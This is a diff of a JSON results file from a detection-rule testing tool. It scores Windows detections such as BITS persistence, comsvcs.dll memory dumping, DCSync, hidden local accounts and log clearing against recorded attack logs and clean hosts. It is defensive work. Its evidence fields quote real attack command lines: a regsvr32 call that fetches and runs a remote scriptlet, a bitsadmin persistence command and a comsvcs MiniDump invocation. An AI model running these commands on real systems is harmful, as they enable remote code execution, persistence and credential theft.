@@ -1,5 +1,5 @@
 {
- "generated_by": "ruleproof reproduce --clean full",
+ "generated_by": "ruleproof test --clean full --siem --write",
  "tools": {
   "python": "3.13.18",
   "evtx": "0.18.0",
@@ -28,9 +28,1083 @@
  "siem": {
   "version": "8.17.0",
   "attack_events": 37364,
-  "clean_events_in_scope": 1619363
+  "clean_events_in_scope": 2836030
  },
  "detections": [
+  {
+   "slug": "bits-job-persistence",
+   "title": "BITS job that starts a program",
+   "level": "high",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1197"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     1
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 3,
+     "recordings_caught": 3,
+     "events": 5,
+     "events_caught": 5
+    },
+    "holdout": {
+     "recordings": 0,
+     "recordings_caught": 0,
+     "events": 0,
+     "events_caught": 0
+    }
+   },
+   "recordings": [
+    {
+     "path": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "split": "tune",
+     "sha256": "6903dff9f218fa027c704c8c445b74e08b952c8d71be79bd0327f1e792d4aa01",
+     "match": [
+      3661,
+      3662
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Execution/exec_sysmon_1_7_jscript9_defense_evasion.evtx",
+     "split": "tune",
+     "sha256": "34588fcca4663a5abf9111b58860d8b0b2b8e0cf67acc61599874daa1edfcc4d",
+     "match": [
+      18851
+     ],
+     "miss": {}
+    },
+    {
+     "path": "Persistence/sysmon_1_persist_bitsjob_SetNotifyCmdLine.evtx",
+     "split": "tune",
+     "sha256": "f2ac975c8dd1671a66ddbff5d9d59aa76f6577956d8c394970cbe11020837f78",
+     "match": [
+      17286,
+      17287
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "The User Account Control window (consent.exe), started by the Appinfo service",
+     "fires": false,
+     "events": 40,
+     "records": {
+      "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx": [
+       3572,
+       4106
+      ],
+      "AutomatedTestingTools/panache_sysmon_vs_EDRTestingScript.evtx": [
+       4886
+      ],
+      "Privilege Escalation/Sysmon_UACME_22.evtx": [
+       5439,
+       5440,
+       5441,
+       5442,
+       5444,
+       5449,
+       5455
+      ],
+      "Privilege Escalation/Sysmon_UACME_23.evtx": [
+       5430,
+       5432
+      ],
+      "Privilege Escalation/Sysmon_UACME_30.evtx": [
+       5402,
+       5404
+      ],
+      "Privilege Escalation/Sysmon_UACME_32.evtx": [
+       5306,
+       5307,
+       5310
+      ],
+      "Privilege Escalation/Sysmon_UACME_33.evtx": [
+       5275
+      ],
+      "Privilege Escalation/Sysmon_UACME_36_FileCreate.evtx": [
+       5496,
+       5499,
+       5502,
+       5504
+      ],
+      "Privilege Escalation/Sysmon_UACME_37_FileCreate.evtx": [
+       5489,
+       5491
+      ],
+      "Privilege Escalation/Sysmon_UACME_38.evtx": [
+       5519
+      ],
+      "Privilege Escalation/Sysmon_UACME_39.evtx": [
+       5529
+      ],
+      "Privilege Escalation/Sysmon_UACME_41.evtx": [
+       5535
+      ],
+      "Privilege Escalation/Sysmon_UACME_43.evtx": [
+       5635,
+       5636
+      ],
+      "Privilege Escalation/Sysmon_UACME_45.evtx": [
+       5665,
+       5667
+      ],
+      "Privilege Escalation/Sysmon_UACME_53.evtx": [
+       5700
+      ],
+      "Privilege Escalation/Sysmon_UACME_54.evtx": [
+       5768
+      ],
+      "Privilege Escalation/Sysmon_UACME_56.evtx": [
+       5948
+      ],
+      "Privilege Escalation/Sysmon_uacme_58.evtx": [
+       143176
+      ],
+      "Privilege Escalation/privesc_unquoted_svc_sysmon_1_11.evtx": [
+       27958,
+       28050
+      ],
+      "Privilege Escalation/sysmon_11_7_1_uacbypass_windirectory_mocking.evtx": [
+       4729
+      ],
+      "Privilege Escalation/sysmon_1_7_elevate_uacbypass_sysprep.evtx": [
+       17719,
+       17726
+      ]
+     }
+    },
+    {
+     "reason": "A different attack: the Windows Update service is tricked into running a planted DLL",
+     "fires": false,
+     "events": 18,
+     "records": {
+      "Defense Evasion/Sysmon 7  Update Session Orchestrator Dll Hijack.evtx": [
+       243512,
+       243514,
+       243516,
+       243520,
+       243523,
+       243527,
+       243532,
+       243534,
+       243538,
+       243540,
+       243544,
+       243547,
+       243550,
+       243552,
+       243556,
+       243558,
+       243562,
+       243565
+      ]
+     }
+    },
+    {
+     "reason": "A different attack: a scheduled task expands a changed windir variable (see the UAC bypass rule)",
+     "fires": false,
+     "events": 1,
+     "records": {
+      "Privilege Escalation/Sysmon_UACME_34.evtx": [
+       5134
+      ]
+     }
+    },
+    {
+     "reason": "Normal Windows and scheduled task activity",
+     "fires": false,
+     "events": 7,
+     "records": {
+      "Defense Evasion/DE_remote_eventlog_svc_crash_byt3bl33d3r_sysmon_17_1_3.evtx": [
+       7382
+      ],
+      "Execution/exec_wmic_xsl_internet_sysmon_3_1_11.evtx": [
+       898
+      ],
+      "Persistence/sysmon_1_persist_bitsjob_SetNotifyCmdLine.evtx": [
+       17292
+      ],
+      "Privilege Escalation/privesc_spoolsv_spl_file_write_sysmon11.evtx": [
+       342406
+      ],
+      "Privilege Escalation/privesc_unquoted_svc_sysmon_1_11.evtx": [
+       27528,
+       27727
+      ],
+      "Privilege Escalation/sysmon_uacbypass_CDSSync_schtask_hijack_byeintegrity5.evtx": [
+       2362768
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 2215,
+      "before": 60,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 2246,
+      "before": 144,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 2323,
+      "before": 140,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 3759,
+      "before": 104,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 1274,
+      "before": 22,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 2617,
+      "before": 49,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 659,
+      "before": 28,
+      "after": 0
+     }
+    },
+    "in_scope": 15093,
+    "before": 547,
+    "after": 0,
+    "noise_before": [
+     {
+      "source": "taskhostw.exe",
+      "count": 142
+     },
+     {
+      "source": "consent.exe",
+      "count": 45
+     },
+     {
+      "source": "appidcertstorecheck.exe",
+      "count": 35
+     },
+     {
+      "source": "microsoftedgeupdate.exe",
+      "count": 33
+     },
+     {
+      "source": "wermgr.exe",
+      "count": 29
+     },
+     {
+      "source": "mousocoreworker.exe",
+      "count": 25
+     },
+     {
+      "source": "musnotification.exe",
+      "count": 21
+     },
+     {
+      "source": "raserver.exe",
+      "count": 20
+     }
+    ],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Persistence/sysmon_1_persist_bitsjob_SetNotifyCmdLine.evtx",
+     "record": 17287,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-05-13T18:03:19.6814780Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\regsvr32.exe",
+      "CommandLine": "/u /s /i:https://raw.githubusercontent.com/3gstudent/SCTPersistence/master/calc.sct scrobj.dll",
+      "ParentImage": "C:\\Windows\\System32\\svchost.exe",
+      "ParentCommandLine": "C:\\Windows\\system32\\svchost.exe -k netsvcs"
+     },
+     "highlight": [
+      "svchost.exe -k netsvcs",
+      "/i:https://raw.githubusercontent.com"
+     ],
+     "note": "The job is finished and the BITS service runs the attached program. The parent is a Windows service host, so the process tree no longer leads to the attacker's shell."
+    },
+    {
+     "recording": "AutomatedTestingTools/PanacheSysmon_vs_AtomicRedTeam01.evtx",
+     "record": 3662,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-07-19T14:48:30.9173484Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\bitsadmin.exe",
+      "CommandLine": "bitsadmin.exe  /setnotifycmdline AtomicBITS C:\\Windows\\system32\\notepad.exe C:\\Windows\\Temp\\bitsadmin_flag.ps1",
+      "ParentImage": "C:\\Windows\\System32\\cmd.exe",
+      "User": "MSEDGEWIN10\\IEUser"
+     },
+     "highlight": [
+      "/setnotifycmdline"
+     ],
+     "note": "The setup step with `bitsadmin`. The program is attached to a download job here."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 5,
+     "elasticsearch": 5,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 71,
+     "elasticsearch": 71,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 547,
+     "elasticsearch": 547,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 5,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "comsvcs-minidump",
+   "title": "Process memory dumped with comsvcs.dll",
+   "level": "high",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1003.001"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     1
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 1,
+     "recordings_caught": 1,
+     "events": 1,
+     "events_caught": 1
+    },
+    "holdout": {
+     "recordings": 0,
+     "recordings_caught": 0,
+     "events": 0,
+     "events_caught": 0
+    }
+   },
+   "recordings": [
+    {
+     "path": "Credential Access/sysmon_10_1_memdump_comsvcs_minidump.evtx",
+     "split": "tune",
+     "sha256": "d1bf591cabf7d21f49936150bfaf433da7665211ba3fd00bc806f4912a6f96b4",
+     "match": [
+      32154
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 2215,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 2246,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 2323,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 3759,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 1274,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 2617,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 659,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 15093,
+    "before": 0,
+    "after": 0,
+    "noise_before": [],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Credential Access/sysmon_10_1_memdump_comsvcs_minidump.evtx",
+     "record": 32154,
+     "event_id": 1,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-08-30T12:54:08.3540495Z",
+     "fields": {
+      "Image": "C:\\Windows\\System32\\rundll32.exe",
+      "CommandLine": "rundll32 C:\\windows\\system32\\comsvcs.dll, MiniDump 4868 C:\\Windows\\System32\\notepad.bin full",
+      "ParentImage": "C:\\Windows\\System32\\wbem\\WmiPrvSE.exe",
+      "User": "MSEDGEWIN10\\IEUser"
+     },
+     "highlight": [
+      "comsvcs.dll, MiniDump 4868"
+     ],
+     "note": "`rundll32` asks `comsvcs.dll` to dump process 4868. The parent is the WMI provider host, so the command came in through WMI."
+    },
+    {
+     "recording": "Credential Access/sysmon_10_1_memdump_comsvcs_minidump.evtx",
+     "record": 32156,
+     "event_id": 10,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2019-08-30T12:54:08.4399572Z",
+     "fields": {
+      "SourceImage": "C:\\Windows\\system32\\rundll32.exe",
+      "TargetImage": "C:\\Windows\\system32\\notepad.exe",
+      "GrantedAccess": "0x1fffff",
+      "CallTrace": "C:\\Windows\\SYSTEM32\\ntdll.dll+9fc24|C:\\Windows\\SYSTEM32\\ntdll.dll+7a747|C:\\Windows\\System32\\KERNEL32.DLL+1c5b4|C:\\Windows\\System32\\KERNEL32.DLL+237f8|C:\\Windows\\SYSTEM32\\dbgcore.DLL+9247|C:\\Windows\\SYSTEM32\\dbgcore.DLL+15dc5|C:\\Windows\\SYSTEM32\\dbgcore.DLL+fec6|C:\\Windows\\SYSTEM32\\dbgcore.DLL+5f56|C:\\Windows\\SYSTEM32\\dbgcore.DLL+69f7|C:\\windows\\system32\\comsvcs.dll+3c3d4|C:\\Windows\\system32\\rundll32.exe+3bcf|C:\\Windows\\system32\\rundll32.exe+6299|C:\\Windows\\System32\\KERNEL32.DLL+17974|C:\\Windows\\SYSTEM32\\ntdll.dll+6a271"
+     },
+     "highlight": [
+      "notepad.exe",
+      "dbgcore.DLL"
+     ],
+     "note": "The matching access event shows that process 4868 was Notepad. The author practised on a harmless process, not on LSASS."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 1,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "dcsync",
+   "title": "Directory replication by a user account (DCSync)",
+   "level": "high",
+   "tactic": "Credential Access",
+   "techniques": [
+    "T1003.006"
+   ],
+   "log_source": {
+    "channels": [
+     "Security"
+    ],
+    "event_ids": [
+     4662
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 1,
+     "recordings_caught": 1,
+     "events": 3,
+     "events_caught": 3
+    },
+    "holdout": {
+     "recordings": 0,
+     "recordings_caught": 0,
+     "events": 0,
+     "events_caught": 0
+    }
+   },
+   "recordings": [
+    {
+     "path": "Credential Access/CA_DCSync_4662.evtx",
+     "split": "tune",
+     "sha256": "679b2ff27af6c932c07bf3e81391e455fae98e69bf3aff0f524e31aadc418131",
+     "match": [
+      202791,
+      202792,
+      202793
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "The domain controller DC1$ replicating, which is its normal job",
+     "fires": false,
+     "events": 3,
+     "records": {
+      "Credential Access/ACL_ForcePwd_SPNAdd_User_Computer_Accounts.evtx": [
+       198238041,
+       198238291,
+       198238842
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 0,
+    "before": 0,
+    "after": 0,
+    "noise_before": [],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Credential Access/CA_DCSync_4662.evtx",
+     "record": 202793,
+     "event_id": 4662,
+     "channel": "Security",
+     "time": "2019-05-08T02:10:43.4872170Z",
+     "fields": {
+      "SubjectUserName": "Administrator",
+      "ObjectServer": "DS",
+      "AccessMask": "0x100",
+      "Properties": "%%7688\r\n\t\t{1131f6ad-9c07-11d1-f79f-00c04fc2dcd2}\r\n\t{19195a5b-6da0-11d0-afd3-00c04fd930c9}\r\n"
+     },
+     "highlight": [
+      "Administrator",
+      "1131f6ad-9c07-11d1-f79f-00c04fc2dcd2"
+     ],
+     "note": "The user `Administrator`, not a domain controller, uses the right *Replicating Directory Changes All*. That right includes password hashes."
+    },
+    {
+     "recording": "Credential Access/ACL_ForcePwd_SPNAdd_User_Computer_Accounts.evtx",
+     "record": 198238041,
+     "event_id": 4662,
+     "channel": "Security",
+     "time": "2019-03-25T10:05:30.6956043Z",
+     "fields": {
+      "SubjectUserName": "DC1$",
+      "ObjectServer": "DS",
+      "AccessMask": "0x100",
+      "Properties": "%%7688\r\n\t\t{1131f6aa-9c07-11d1-f79f-00c04fc2dcd2}\r\n\t{19195a5b-6da0-11d0-afd3-00c04fd930c9}\r\n"
+     },
+     "highlight": [
+      "DC1$"
+     ],
+     "note": "Normal replication for comparison. The account is `DC1$`, a domain controller, so the rule stays silent."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 3,
+     "elasticsearch": 3,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 6,
+     "elasticsearch": 6,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 0,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "hidden-local-account",
+   "title": "Local account with a hidden name",
+   "level": "high",
+   "tactic": "Persistence",
+   "techniques": [
+    "T1136.001",
+    "T1564.002"
+   ],
+   "log_source": {
+    "channels": [
+     "Microsoft-Windows-Sysmon/Operational"
+    ],
+    "event_ids": [
+     13
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 1,
+     "recordings_caught": 1,
+     "events": 1,
+     "events_caught": 1
+    },
+    "holdout": {
+     "recordings": 0,
+     "recordings_caught": 0,
+     "events": 0,
+     "events_caught": 0
+    }
+   },
+   "recordings": [
+    {
+     "path": "Persistence/persistence_hidden_local_account_sysmon.evtx",
+     "split": "tune",
+     "sha256": "c472b0b7808c310b910af5e099ac7bcbf803adfd68d4edb56c73bf01e9c4bb8c",
+     "match": [
+      596571
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "Accounts with normal names. They may be malicious too, but this rule is only about hidden names",
+     "fires": false,
+     "events": 5,
+     "records": {
+      "Persistence/sysmon_local_account_creation_and_added_admingroup_12_13.evtx": [
+       2134365,
+       2134385,
+       2134399,
+       2134408,
+       2134411
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 216136,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 473881,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 175364,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-ad": {
+      "in_scope": 104542,
+      "before": 5,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 66628,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 104031,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 10929,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 1151511,
+    "before": 5,
+    "after": 0,
+    "noise_before": [
+     {
+      "source": "lsass.exe",
+      "count": 5
+     }
+    ],
+    "hits_after": []
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 0
+   },
+   "evidence": [
+    {
+     "recording": "Persistence/persistence_hidden_local_account_sysmon.evtx",
+     "record": 596571,
+     "event_id": 13,
+     "channel": "Microsoft-Windows-Sysmon/Operational",
+     "time": "2020-12-18T17:56:07.0178175Z",
+     "fields": {
+      "Image": "C:\\Windows\\system32\\lsass.exe",
+      "TargetObject": "HKLM\\SAM\\SAM\\Domains\\Account\\Users\\Names\\hideme0007$\\(Default)",
+      "Details": "Binary Data"
+     },
+     "highlight": [
+      "hideme0007$"
+     ],
+     "note": "LSASS writes the new account into the account database. The `$` at the end hides it from `net user`."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 0,
+     "elasticsearch": 0,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 6,
+     "elasticsearch": 6,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 5,
+     "elasticsearch": 5,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 0,
+     "extra": 0
+    }
+   }
+  },
+  {
+   "slug": "log-cleared",
+   "title": "Security event log cleared",
+   "level": "high",
+   "tactic": "Defense Evasion",
+   "techniques": [
+    "T1070.001"
+   ],
+   "log_source": {
+    "channels": [
+     "Security"
+    ],
+    "event_ids": [
+     1102
+    ]
+   },
+   "attack": {
+    "tune": {
+     "recordings": 1,
+     "recordings_caught": 0,
+     "events": 1,
+     "events_caught": 0
+    },
+    "holdout": {
+     "recordings": 1,
+     "recordings_caught": 1,
+     "events": 1,
+     "events_caught": 1
+    }
+   },
+   "recordings": [
+    {
+     "path": "Defense Evasion/DE_104_system_log_cleared.evtx",
+     "split": "tune",
+     "sha256": "5579cdca073ee4864ea82d656aa2d25400b5c1e85b8e688db5d85f6dc558c2af",
+     "match": [],
+     "miss": {
+      "27736": "The System log was cleared. Windows records that as event 104 in the System log, which this rule does not read"
+     }
+    },
+    {
+     "path": "Defense Evasion/DE_1102_security_log_cleared.evtx",
+     "split": "holdout",
+     "sha256": "a0615707b547a2ac254688fd725c3c590f62440fc9b7947c2843dd40498a39e8",
+     "match": [
+      452811
+     ],
+     "miss": {}
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "The author cleared the Security log before starting the recording. The rule fires correctly, but this is not the attack that was recorded, so it is not counted",
+     "fires": true,
+     "events": 23,
+     "records": {
+      "Command and Control/DE_RDP_Tunnel_5156.evtx": [
+       227693
+      ],
+      "Credential Access/ACL_ForcePwd_SPNAdd_User_Computer_Accounts.evtx": [
+       198238040
+      ],
+      "Credential Access/CA_chrome_firefox_opera_4663.evtx": [
+       4987
+      ],
+      "Credential Access/Zerologon_VoidSec_CVE-2020-1472_4626_LT3_Anonym_follwedby_4742_DC_Anony_DC.evtx": [
+       768617
+      ],
+      "Credential Access/kerberos_pwd_spray_4771.evtx": [
+       887106
+      ],
+      "Credential Access/remote_pwd_reset_rpc_mimikatz_postzerologon_target_DC.evtx": [
+       769792
+      ],
+      "Credential Access/remote_sam_registry_access_via_backup_operator_priv.evtx": [
+       2988521
+      ],
+      "Defense Evasion/DE_suspicious_remote_eventlog_svc_access_5145.evtx": [
+       772605
+      ],
+      "Discovery/dicovery_4661_net_group_domain_admins_target.evtx": [
+       565591
+      ],
+      "Discovery/discovery_bloodhound.evtx": [
+       32853
+      ],
+      "Discovery/discovery_psloggedon.evtx": [
+       32950
+      ],
+      "Lateral Movement/LM_4624_mimikatz_sekurlsa_pth_source_machine.evtx": [
+       432901
+      ],
+      "Lateral Movement/LM_ScheduledTask_ATSVC_target_host.evtx": [
+       566821
+      ],
+      "Lateral Movement/LM_WMIC_4648_rpcss.evtx": [
+       433307
+      ],
+      "Lateral Movement/net_share_drive_5142.evtx": [
+       6272
+      ],
+      "Lateral Movement/remote task update 4624 4702 same logonid.evtx": [
+       2171289
+      ],
+      "Persistence/DACL_DCSync_Right_Powerview_ Add-DomainObjectAcl.evtx": [
+       198242566
+      ],
+      "Persistence/persistence_security_dcshadow_4742.evtx": [
+       203050
+      ],
+      "Privilege Escalation/4624 LT3 AnonymousLogon Localhost - JuicyPotato.evtx": [
+       25048
+      ],
+      "Privilege Escalation/NTLM2SelfRelay-med0x2e-security_4624_4688.evtx": [
+       21365
+      ],
+      "Privilege Escalation/Runas_4624_4648_Webshell_CreateProcessAsUserA.evtx": [
+       161471
+      ],
+      "Privilege Escalation/samaccount_spoofing_CVE-2021-42287_CVE-2021-42278_DC_securitylogs.evtx": [
+       2982081
+      ],
+      "Privilege Escalation/security_4624_4673_token_manip.evtx": [
+       18195
+      ]
+     }
+    }
+   ],
+   "clean": {
+    "hosts": {
+     "win10-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win11-client-2023": {
+      "in_scope": 1,
+      "before": 1,
+      "after": 1
+     },
+     "win2022-ad": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-evtx": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win2022-0-20348-azure": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     },
+     "win7-x86": {
+      "in_scope": 0,
+      "before": 0,
+      "after": 0
+     }
+    },
+    "in_scope": 1,
+    "before": 1,
+    "after": 1,
+    "noise_before": [
+     {
+      "source": "",
+      "count": 1
+     }
+    ],
+    "hits_after": [
+     {
+      "host": "win11-client-2023",
+      "record": 2625,
+      "fields": {
+       "SubjectUserName": "Administrator"
+      }
+     }
+    ]
+   },
+   "false_positive_limit": {
+    "subset": 0,
+    "full": 1
+   },
+   "evidence": [
+    {
+     "recording": "Defense Evasion/DE_1102_security_log_cleared.evtx",
+     "record": 452811,
+     "event_id": 1102,
+     "channel": "Security",
+     "time": "2019-03-19T23:35:07.5242021Z",
+     "fields": {
+      "SubjectUserName": "user01",
+      "SubjectDomainName": "EXAMPLE",
+      "SubjectLogonId": "0x17dad",
+      "Computer": "PC01.example.corp"
+     },
+     "highlight": [
+      "user01"
+     ],
+     "note": "The event names the account that cleared the log and its logon session."
+    }
+   ],
+   "siem": {
+    "tuned_attack": {
+     "local": 24,
+     "elasticsearch": 24,
+     "identical": true
+    },
+    "tuned_clean": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "untuned_attack": {
+     "local": 24,
+     "elasticsearch": 24,
+     "identical": true
+    },
+    "untuned_clean": {
+     "local": 1,
+     "elasticsearch": 1,
+     "identical": true
+    },
+    "plain_mapping": {
+     "missed": 0,
+     "extra": 0
+    }
+   }
+  },
   {
    "slug": "lsass-memory-access",
    "title": "LSASS memory read by a suspicious caller",
@@ -69,8 +1143,7 @@
      "match": [
       4112
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/CA_sysmon_hashdump_cmd_meterpreter.evtx",
@@ -79,8 +1152,7 @@
      "match": [
       9065
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/babyshark_mimikatz_powershell.evtx",
@@ -90,8 +1162,7 @@
       22,
       30
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/ppl_bypass_ppldump_knowdll_hijack_sysmon_security.evtx",
@@ -100,12 +1171,7 @@
      "match": [
       564598
      ],
-     "miss": {},
-     "benign": {
-      "564590": "PPLdump.exe asks only for 0x1000 (limited query), which cannot read memory",
-      "564591": "PPLdump.exe asks only for 0x1000 (limited query), which cannot read memory",
-      "564597": "Normal services.exe activity through EventAggregation.dll"
-     }
+     "miss": {}
     },
     {
      "path": "Credential Access/sysmon_10_11_lsass_memdump.evtx",
@@ -115,8 +1181,7 @@
       4434,
       4442
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/sysmon_10_11_outlfank_dumpert_and_andrewspecial_memdump.evtx",
@@ -133,8 +1198,7 @@
      ],
      "miss": {
       "238386": "AndrewSpecial's first handle: a WOW64 process, so the call starts in ntdll.dll like normal software. Its second handle (238388) is caught"
-     },
-     "benign": {}
+     }
     },
     {
      "path": "Credential Access/sysmon_10_lsass_mimikatz_sekurlsa_logonpasswords.evtx",
@@ -143,8 +1207,7 @@
      "match": [
       4807
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/sysmon_2x10_lsass_with_different_pid_RtlCreateProcessReflection.evtx",
@@ -155,8 +1218,7 @@
       "2125126": "ProcDump opens LSASS with full access, but no minidump library is in the call trace",
       "2125128": "ProcDump64 opens LSASS with full access, but no minidump library is in the call trace",
       "2125129": "ProcDump64 clones LSASS (RtlCreateProcessReflection) and dumps the clone"
-     },
-     "benign": {}
+     }
     },
     {
      "path": "Credential Access/sysmon_3_10_Invoke-Mimikatz_hosted_Github.evtx",
@@ -165,8 +1227,7 @@
      "match": [
       10273
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Credential Access/tutto_malseclogon.evtx",
@@ -175,8 +1236,7 @@
      "match": [],
      "miss": {
       "619520": "MalSeclogon asks for 0x1410 from an ordinary executable, the same pattern as many installers"
-     },
-     "benign": {}
+     }
     },
     {
      "path": "Defense Evasion/DE_BYOV_Zam64_CA_Memdump_sysmon_7_10.evtx",
@@ -185,8 +1245,7 @@
      "match": [],
      "miss": {
       "20013": "The tool uses a vulnerable driver; the visible call looks like a normal OpenProcess"
-     },
-     "benign": {}
+     }
     },
     {
      "path": "Discovery/discovery_meterpreter_ps_cmd_process_listing_sysmon_10.evtx",
@@ -195,8 +1254,7 @@
      "match": [
       8341
      ],
-     "miss": {},
-     "benign": {}
+     "miss": {}
     },
     {
      "path": "Persistence/sysmon_20_21_1_CommandLineEventConsumer.evtx",
@@ -205,8 +1263,7 @@
      "match": [],
      "miss": {
       "16118": "python.exe asks for 0x1410 through ctypes; nothing in the call trace separates it from normal software"
-     },
-     "benign": {}
+     }
     },
     {
      "path": "Privilege Escalation/sysmon_privesc_from_admin_to_system_handle_inheritance.evtx",
@@ -215,8 +1272,30 @@
      "match": [],
      "miss": {
       "16149": "python.exe opens LSASS to inherit its SYSTEM token, not to read its memory"
-     },
-     "benign": {}
+     }
+    }
+   ],
+   "ignored": [
+    {
+     "reason": "PPLdump.exe asks only for limited query rights (0x1000), which cannot read memory",
+     "fires": false,
+     "events": 2,
